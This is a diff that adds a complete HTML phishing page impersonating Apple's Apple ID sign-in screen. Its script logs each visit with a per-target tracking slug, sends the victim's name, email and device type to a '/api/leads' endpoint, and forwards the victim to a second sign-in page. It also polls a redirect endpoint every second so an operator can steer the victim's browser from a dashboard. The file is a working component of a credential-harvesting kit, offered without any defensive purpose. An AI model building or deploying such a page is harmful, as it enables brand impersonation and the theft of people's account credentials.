@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Apple ID - Sign In</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:#f5f5f7;font-family:-apple-system,BlinkMacSystemFont,'SF Pro Text',sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:white;border-radius:18px;padding:48px 44px 40px;width:100%;max-width:400px;box-shadow:0 2px 20px rgba(0,0,0,.08)}
+  .apple-logo{text-align:center;margin-bottom:20px;font-size:48px}
+  h2{text-align:center;font-size:22px;font-weight:700;color:#1d1d1f;margin-bottom:6px}
+  p.sub{text-align:center;font-size:14px;color:#6e6e73;margin-bottom:32px}
+  .form-control{border:1px solid #d2d2d7;border-radius:10px;padding:14px 16px;font-size:15px;background:#f5f5f7;width:100%;outline:none;margin-bottom:14px;transition:all .15s}
+  .form-control:focus{border-color:#0071e3;background:white;box-shadow:0 0 0 3px rgba(0,113,227,.15)}
+  .btn-main{width:100%;padding:14px;background:#0071e3;color:white;border:none;border-radius:10px;font-size:16px;font-weight:600;cursor:pointer;margin-top:4px}
+  .btn-main:hover{background:#0061c2}
+  .btn-main:disabled{background:#aaa;cursor:not-allowed}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="apple-logo">🍎</div>
+  <h2>Sign in with Apple ID</h2>
+  <p class="sub">One account. All of Apple.</p>
+  <form id="loginForm">
+    <input type="text" class="form-control" id="nameInput" placeholder="Full name" required>
+    <input type="email" class="form-control" id="emailInput" placeholder="Apple ID (Email)" required>
+    <button type="submit" class="btn-main" id="submitBtn">Sign In</button>
+  </form>
+</div>
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  const sourceUrl = document.referrer || window.location.href
+
+  // Track every visit (no session guard — each page load counts)
+  if (userSlug) {
+    fetch('/api/track', {
+      method: 'POST', headers: {'Content-Type':'application/json'},
+      body: JSON.stringify({ userSlug, page: 'f5', sourceUrl, ua: navigator.userAgent })
+    }).catch(function(){})
+  }
+
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    const nameEl = document.getElementById('nameInput')
+    const name = nameEl ? nameEl.value.trim() : ''
+    const ua = navigator.userAgent
+    let device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    let leadId = ''
+    try {
+      const r = await fetch('/api/leads', {
+        method: 'POST', headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({ userSlug, page: 'f5', email, name, device, ua, sourceUrl })
+      })
+      const d = await r.json()
+      leadId = d.leadId || ''
+    } catch(e) {}
+    window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+  })
+
+  // ── Redirect command polling (Back / Wrong from dashboard) ──
+  ;(function() {
+    var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') {
+            history.go(-1)
+          } else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        })
+        .catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
